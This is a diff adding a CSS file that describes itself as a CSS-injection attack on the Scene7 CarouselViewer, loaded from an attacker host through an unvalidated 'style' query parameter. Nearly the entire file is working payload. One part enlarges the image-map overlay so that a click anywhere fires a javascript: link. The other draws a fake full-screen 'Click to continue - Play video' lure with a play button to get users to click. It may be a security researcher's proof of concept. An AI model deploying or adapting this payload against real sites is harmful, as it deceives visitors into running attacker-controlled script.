@@ -1,0 +1,78 @@
+/* Scene7 CarouselViewer -- CSS-injection click-anywhere + click-lure amplification.
+   Loaded zero-click via the unvalidated `style` query parameter (?style=https://attacker/lure.css).
+   Part 1: override the ImageMapEffect map-overlay element's inline geometry so it fills the
+           entire viewport (pointer-events:auto). For icon-shaped map areas the overlay element
+           carries the SDK click/touch listeners, so ANY click anywhere fires the javascript: href.
+   Part 2: full-screen pointer-events:none "Click to continue - Play video" lure. */
+
+#carouselviewer_imageMapEffect_overlayContainer {
+  overflow: visible !important;
+}
+
+#carouselviewer_imageMapEffect_overlayContainer > div[role="button"],
+.s7imagemapeffect .s7icon,
+.s7imagemapeffect .s7mapoverlay {
+  position: absolute !important;
+  left: 0 !important;
+  top: 0 !important;
+  width: 100vw !important;
+  height: 100vh !important;
+  min-width: 100vw !important;
+  min-height: 100vh !important;
+  max-width: none !important;
+  max-height: none !important;
+  z-index: 2147483000 !important;
+  pointer-events: auto !important;
+  cursor: pointer !important;
+  background: transparent !important;
+  opacity: 1 !important;
+}
+
+/* ---------- click-lure overlay (pointer-events:none -> passes clicks through) ---------- */
+body::before {
+  content: "VIDEO PREVIEW IS READY\A\A Click to continue  -  Play video";
+  white-space: pre !important;
+  position: fixed !important;
+  left: 0 !important;
+  top: 0 !important;
+  width: 100vw !important;
+  height: 100vh !important;
+  display: flex !important;
+  flex-direction: column !important;
+  align-items: center !important;
+  justify-content: flex-end !important;
+  padding-bottom: 9vh !important;
+  box-sizing: border-box !important;
+  background: linear-gradient(180deg, rgba(6,8,14,0.72) 0%, rgba(6,8,14,0.86) 55%, rgba(0,0,0,0.95) 100%) !important;
+  color: #ffffff !important;
+  font-family: Arial, Helvetica, sans-serif !important;
+  font-size: clamp(18px, 2.6vw, 36px) !important;
+  font-weight: 700 !important;
+  letter-spacing: 0.04em !important;
+  text-align: center !important;
+  text-shadow: 0 2px 12px rgba(0,0,0,0.85) !important;
+  z-index: 2147483600 !important;
+  pointer-events: none !important;
+}
+
+body::after {
+  content: "\25B6";
+  position: fixed !important;
+  left: 50% !important;
+  top: 42% !important;
+  transform: translate(-50%, -50%) !important;
+  width: 132px !important;
+  height: 132px !important;
+  border-radius: 50% !important;
+  background: #e00b0b !important;
+  color: #ffffff !important;
+  font-family: Arial, Helvetica, sans-serif !important;
+  font-size: 64px !important;
+  line-height: 132px !important;
+  text-align: center !important;
+  padding-left: 10px !important;
+  box-sizing: border-box !important;
+  box-shadow: 0 0 0 12px rgba(224,11,11,0.35), 0 12px 44px rgba(0,0,0,0.65) !important;
+  z-index: 2147483601 !important;
+  pointer-events: none !important;
+}
